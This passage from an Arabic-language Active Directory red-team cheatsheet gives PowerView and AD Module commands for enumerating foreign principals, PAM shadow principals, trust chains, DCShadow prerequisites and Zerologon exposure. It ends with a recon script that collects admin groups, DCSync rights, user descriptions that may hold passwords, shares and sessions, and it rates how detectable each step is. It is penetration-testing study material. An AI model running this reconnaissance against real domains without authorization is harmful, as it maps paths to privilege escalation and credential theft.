+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig high" role="img" aria-label="صاخب"></span> DCSync على أي حساب (حتى لو مش كل الدومين) بيعمل Event <strong>4662</strong> على <code>DS-Replication-Get-Changes</code>‏،‏ وتزوير inter-realm ticket بيبان كـ anomaly لأي أداة MDI/ATA‏.‏</p>
+<p class="k k-ref"><strong>الاستغلال الكامل‏:‏</strong> قسم 2.1 و 3.1 في نوت <a href="AD-Trusts-Cross-Forest.html">AD-Trusts-Cross-Forest</a>‏.‏</p>
+<h4 id="AD-Enumeration-Cheatsheet-s103">لاقي FSPs (Foreign Security Principals) في جروبات مميزة <a class="anchor" href="#AD-Enumeration-Cheatsheet-s103" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-DomainObject -SearchBase &quot;CN=ForeignSecurityPrincipals,$((Get-NetDomain).distinguishedname)&quot;
+Get-DomainGroup -MemberIdentity &quot;&lt;SID-من-فورست-تاني&gt;&quot;  <span class="c"> # <bdi dir="rtl">الجروب ده عضو في أنهي جروبات محلية</bdi></span>
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+Get-ADObject -SearchBase &quot;CN=ForeignSecurityPrincipals,$((Get-ADDomain).DistinguishedName)&quot; -Filter *
+
+<span class="c"># <bdi dir="rtl">فك الـ SID لاسم (لو الدومين التاني وصول ليك)</bdi></span>
+ConvertFrom-SID &lt;SID&gt;</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> لما يوزر/جروب من دومين تاني (عبر trust) يتضاف لجروب عندك‏،‏ AD بيعمل له &quot;ظل&quot; (shadow object) جوه <code>CN=ForeignSecurityPrincipals</code> باسمه بس SID الأصلي‏.‏ لو لقيت FSP جوه جروب مميز (Domain Admins‏،‏ Administrators المحلي‏،‏ ...) يبقى فيه يوزر من دومين/فورست تاني ليه صلاحية عندك — اتجاه هجوم مباشر لو قدرت توصل لذلك الحساب في دومينه الأصلي‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig low" role="img" aria-label="هادي"></span> قراءة LDAP عادية‏.‏</p>
+<p class="k k-ref"><strong>إنومريشن تفصيلي خطوة بخطوة + خلفية الـ Groups‏:‏</strong> قسم 5 في نوت <a href="AD-Trusts-Cross-Forest.html">AD-Trusts-Cross-Forest</a>‏.‏</p>
+<h4 id="AD-Enumeration-Cheatsheet-s104">فحص الـ PAM Trust (Bastion / Red Forest) <a class="anchor" href="#AD-Enumeration-Cheatsheet-s104" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">هل فيه trust من نوع PAM مربوط؟ (trustAttributes بت PIM_TRUST = 0x400)</bdi></span>
+Get-DomainTrust | ?{([int]$_.TrustAttributes -band 0x400)}
+
+<span class="c"># <bdi dir="rtl">AD Module موازي</bdi></span>
+Get-ADTrust -Filter * | ?{$_.TrustAttributes -band 0x400}
+
+<span class="c"># <bdi dir="rtl">أعضاء الـ Shadow Principals (على الـ bastion forest نفسه)</bdi></span>
+Get-ADObject -SearchBase &quot;CN=Shadow Principal Configuration,CN=Services,CN=Configuration,$((Get-ADDomain).DistinguishedName)&quot; -Filter * -Properties msDS-ShadowPrincipalSid,member</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> الـ PAM Trust (Bastion/Red Forest) معمول أصلًا عشان الـ Tier-0 admins يستخدموا حسابات مؤقتة من فورست منفصل ومعزول‏.‏ <strong>Shadow Principals</strong> هما الحيلة‏:‏ object جوه الـ bastion forest بيحمل SID جروب حساس من الفورست الإنتاجي (<code>msDS-ShadowPrincipalSid</code>)‏،‏ فأي عضو فيه بياخد نفس صلاحيات الجروب ده <strong>من غير ما يتحط فعليًا جوه الجروب الحقيقي</strong>‏.‏ لو إنت عضو في Shadow Principal‏،‏ تدخل على الإنتاج مباشرة بنفس صلاحياته‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig low" role="img" aria-label="هادي"></span> القراءة هادية‏؛‏ استخدام التذكرة الناتجة للدخول على الإنتاج فعليًا <span class="sig med" role="img" aria-label="متوسط"></span> (بيبان كـ auth عادي من الـ bastion لكن MDI بيربط الاتنين لو مهيّأ صح)‏.‏</p>
+<p class="k k-ref"><strong>الاستغلال الكامل‏:‏</strong> قسم 6 في نوت <a href="AD-Trusts-Cross-Forest.html">AD-Trusts-Cross-Forest</a>‏.‏</p>
+<h4 id="AD-Enumeration-Cheatsheet-s105">ابني خريطة الـ Trust Transitivity (مش بس الاتصال المباشر) <a class="anchor" href="#AD-Enumeration-Cheatsheet-s105" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">كل الـ trusts من كل دومين تقدر توصله، مش بس دومينك</bdi></span>
+Get-DomainTrust -Domain domain1.local
+Get-DomainTrustMapping                      <span class="c"> # <bdi dir="rtl">بيدور recursive على كل الـ trusts اللي يقدر يوصلها</bdi></span>
+
+<span class="c"># <bdi dir="rtl">AD Module (دومين واحد بس، كرّرها يدويًا لكل دومين تلاقيه)</bdi></span>
+Get-ADTrust -Filter * -Server domain1.local</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> تذكرة الـ Kerberos بتعدي عبر trusts متعددة لو كانت كلها <strong>transitive</strong> (زي Child‏→‏Root‏→‏External في نفس السلسلة)‏،‏ حتى لو مفيش trust مباشر بين أول وآخر دومين‏.‏ يعني ممكن توصل لدومين D مش بتاعك ولا ليه trust مباشر مع دومينك‏،‏ لكن عن طريق A‏→‏B‏→‏C‏→‏D (كل وحدة فيهم transitive) تقدر تعمل referral من واحدة للتانية لحد ما توصل‏.‏ ارسم خريطة كل الـ trusts اللي تقدر توصلها (<code>Get-DomainTrustMapping</code> بيعمل كده تلقائي) قبل ما تفترض إن مفيش طريق للهدف‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig low" role="img" aria-label="هادي"></span> استعلامات LDAP عادية‏،‏ بس <code>Get-DomainTrustMapping</code> بيضرب كذا دومين ورا بعض (صاخب نسبيًا لو الشبكة كبيرة)‏.‏</p>
+<p class="k k-ref"><strong>مثال كامل (Child ‏→‏ External ‏→‏ Child تاني)‏:‏</strong> قسم 8 في نوت <a href="AD-Trusts-Cross-Forest.html">AD-Trusts-Cross-Forest</a>‏.‏</p>
+<h4 id="AD-Enumeration-Cheatsheet-s106">متطلبات DCShadow <a class="anchor" href="#AD-Enumeration-Cheatsheet-s106" aria-label="لينك القسم ده">#</a></h4>
+<p class="k k-note"><strong>الشرح‏:‏</strong> مش إنومريشن LDAP تقليدي — محتاج تكون DA أو عندك نفس صلاحيات DCSync (<code>DS-Replication-Get-Changes[-All]</code>) <strong>+</strong> صلاحية تسجيل Object جديد كـ &quot;DC&quot; مؤقت على الـ <strong>Configuration partition</strong> (<code>CN=Configuration,DC=...</code>)‏.‏ افحص صلاحياتك هناك بنفس طريقة فحص DCSync فوق‏،‏ بس على الـ Configuration partition مش جذر الدومين‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig high" role="img" aria-label="صاخب"></span> بتعمل نفسك Domain Controller مؤقت (RPC services جديدة) — أدوات حديثة وMDI بيكتشفوه رغم إنه بيتجاوز logs الـ replication العادية‏.‏</p>
+<p class="k k-ref"><strong>التفاصيل‏:‏</strong> نوت <a href="AD-Domain-Persistence.html">AD-Domain-Persistence</a>‏.‏</p>
+<h4 id="AD-Enumeration-Cheatsheet-s107">فحص Zerologon (CVE-2020-1472) <a class="anchor" href="#AD-Enumeration-Cheatsheet-s107" aria-label="لينك القسم ده">#</a></h4>
+<p class="k k-note"><strong>الشرح‏:‏</strong> ثغرة في بروتوكول <strong>Netlogon</strong> مش في الـ LDAP — مفيش حاجة &quot;تنومريها&quot; غير إنك تتأكد من <strong>الباتش</strong> (<code>KB4556836</code> فما بعده = متصلّح)‏.‏</p>
+<p class="k k-warn"><strong>تحذير أمان‏:‏</strong> استغلالها بيرسّت باسورد حساب الـ DC نفسه (<code>DC$</code>) لصفر — ده <strong>بيكسر الـ domain trust بتاع الـ DC</strong> لو ما اتعملوش reset صح بعدها بمعرفة كاملة لإيه اللي بيحصل‏.‏ ما تستخدمهاش إلا في لاب معزول مملوك/مرخّص لك فيه رسميًا بالكامل‏،‏ ومتجربهاش على أي بيئة إنتاج خالص‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig high" role="img" aria-label="صاخب"></span><span class="sig high" role="img" aria-label="صاخب"></span> — مدمّرة لو اتعملت غلط أو على بيئة مش بتاعتك‏.‏</p>
+<h2 id="AD-Enumeration-Cheatsheet-s108">سكريبت Recon سريع (All-in-one) <a class="anchor" href="#AD-Enumeration-Cheatsheet-s108" aria-label="لينك القسم ده">#</a></h2>
+<p class="k k-note"><strong>الفكرة‏:‏</strong> أول ما تدخل كـ يوزر عادي‏،‏ شغّل البلوك ده (جوه <strong>InviShell</strong> + PowerView محمّل) عشان يجمّع أهم المعلومات في ملفات جوه فولدر <code>Enum\</code> ‏←‏ تذاكرها offline بدل ما تفضل تضرب queries على الـ DC‏.‏ ده نسخة متحسّنة ومصلّحة من سكريبت enumeration شائع‏.‏</p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">جهّز الجلسة والفولدر</bdi></span>
+$host.ui.RawUI.WindowTitle = &quot;$env:computername $env:username&quot;
+New-Item -ItemType Directory -Force -Path .\Enum | Out-Null
+
+<span class="c"># <bdi dir="rtl">الدومين والـ trusts</bdi></span>
+Get-Domain | select Forest,Name,DomainControllers | Format-List | Out-File .\Enum\Domain.txt
+Get-ADTrust -Filter * | select Source,Target,Direction,TrustType,TGTDelegation,TrustAttributes,DisallowTransivity,ForestTransitive,IntraForest,SelectiveAuthentication,SIDFilteringForestAware,SIDFilteringQuarantined | Out-File .\Enum\Trusts.txt
+
+<span class="c"># <bdi dir="rtl">اليوزرز (بالـ description – ساعات فيها باسوردات) والجروبات المهمة</bdi></span>
+Get-DomainUser | select samaccountname,description | Out-File .\Enum\Users-Descriptions.txt
+Get-DomainUser | select -Expand samaccountname | Out-File .\Enum\Users.txt
+Get-DomainGroupMember 'Domain Admins' -Recurse | select MemberName | Out-File .\Enum\DomainAdmins.txt
+Get-DomainGroupMember 'Enterprise Admins' -Recurse -Domain (Get-Domain).Forest.RootDomain 2&gt;$null | select MemberName | Out-File .\Enum\EnterpriseAdmins.txt
+
+<span class="c"># <bdi dir="rtl">مين عنده DCSync (Replication rights) على الدومين</bdi></span>
+Get-ObjectAcl -ResolveGUIDs | ? { $_.ObjectAceType -like &quot;*DS-Replication-Get-Changes*&quot; } |
+  select ObjectDN, @{N='Identity';E={ConvertFrom-SID $_.SecurityIdentifier}}, SecurityIdentifier, ActiveDirectoryRights, ObjectAceType |
+  Out-File .\Enum\DCSync-Rights.txt
+
+<span class="c"># <bdi dir="rtl">الأجهزة <i>←</i> قائمة نظيفة (trim + شيل الفاضي) لاستخدامها في الـ hunting</bdi></span>
+Get-DomainComputer | select -Expand dnshostname |
+  ForEach-Object { $_.Trim() } | Where-Object { $_ } |
+  Set-Content -Encoding ascii .\Enum\servers.txt
+
+<span class="c"># <bdi dir="rtl">الـ shares اللي ليك وصول عليها + مين فين (sessions) + فين إنت local admin</bdi></span>
+$computers = Get-Content .\Enum\servers.txt
+Find-DomainShare -CheckShareAccess -ComputerName $computers | Out-File .\Enum\Shares.txt
+Invoke-SessionHunter -NoPortScan -RawResults -Targets .\Enum\servers.txt | select Hostname,UserSession,Access | Out-File .\Enum\Sessions.txt
+Find-PSRemotingLocalAdminAccess -Verbose | Out-File .\Enum\PSRemoting-LocalAdmin.txt
+
+<span class="c"># <bdi dir="rtl">أنا مين؟ (الجروبات بتاعتي + صلاحياتي على الـ objects)</bdi></span>
+Get-DomainUser -Identity $env:username | select * | Out-File .\Enum\ME.txt
+Get-DomainGroup -MemberIdentity $env:username | select name | Out-File -Append .\Enum\ME.txt
+Invoke-ACLScanner -ResolveGUIDs | ? { $_.IdentityReferenceName -match 'StudentUsers' } | Out-File -Append .\Enum\ME.txt</code></pre></div>
+<p class="k k-note"><strong>أهم التصليحات اللي عملتها على السكريبت الأصلي‏:‏</strong></p>
+<ul>
+<li><code>SIDFilteringForestAware,SID,FilteringQuarantined</code> كان <strong>مكسور</strong> (اسم الخاصية اتقسم) ‏←‏ الصح <strong><code>SIDFilteringQuarantined</code></strong> (خاصية واحدة)‏.‏</li>
+<li><code>Get-NetDomain</code> / <code>Get-NetGroupMember</code> (أسامي PowerView قديمة) ‏←‏ <strong><code>Get-Domain</code></strong> / <strong><code>Get-DomainGroupMember</code></strong>‏.‏</li>
+<li>سلسلة الملفات المتعرّجة (<code>cp.txt</code> ‏→‏ <code>cp2.txt</code> ‏→‏ <code>servers.txt</code> مع <code>rm .\Enmrations\...</code> اللي فيها typo) ‏←‏ <strong>pipeline واحد نضيف</strong> (<code>trim</code> + شيل الفاضي + <code>Set-Content ascii</code>)‏.‏</li>
+<li>الفولدر توحّد لـ <strong><code>.\Enum\</code></strong> (الأصلي كان <code>Enumrations</code> و <code>Enmrations</code> – اتنين مكتوبين غلط ومختلفين)‏.‏</li>
+<li>ضفت <strong>Enterprise Admins</strong> و قائمة <code>servers.txt</code> بـ <code>dnshostname</code> (بدل <code>cn</code>) عشان الـ hunting يشتغل على أسماء كاملة‏.‏</li>
+</ul>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig med" role="img" aria-label="متوسط"></span> السكريبت بيضرب queries كتير بسرعة ‏←‏ لو عايز أهدى‏،‏ شغّله على دفعات أو استخدم AD Module / ADWS (قسم 4)‏.‏ الـ <code>Find-DomainShare</code> و <code>Invoke-SessionHunter</code> بيلمسوا أجهزة كتير (صاخب نسبيًا)‏.‏</p>
+
+</article>
+<nav class="pager" aria-label="النوتة السابقة والتالية"><i></i><a rel="next" href="Windows-Local-PrivEsc.html"><span>اللي بعدها</span><b dir="ltr">Windows Local PrivEsc</b></a></nav>
+</main></div>
+<dialog class="search" aria-label="ابحث في النوتات"><form method="dialog"><input type="search" autocomplete="off" spellcheck="false" placeholder="مثلًا: RBCD أو DCSync أو باسورد" aria-label="ابحث في النوتات"><button>اقفل</button></form><p class="count" role="status"></p><ol class="results"></ol></dialog>
+<dialog class="zoom" aria-label="الصورة مكبّرة"><form method="dialog"><button>اقفل</button></form><div tabindex="0"><img alt=""></div></dialog>
+<script src="assets/site.js" defer></script>
+</body>
+</html>
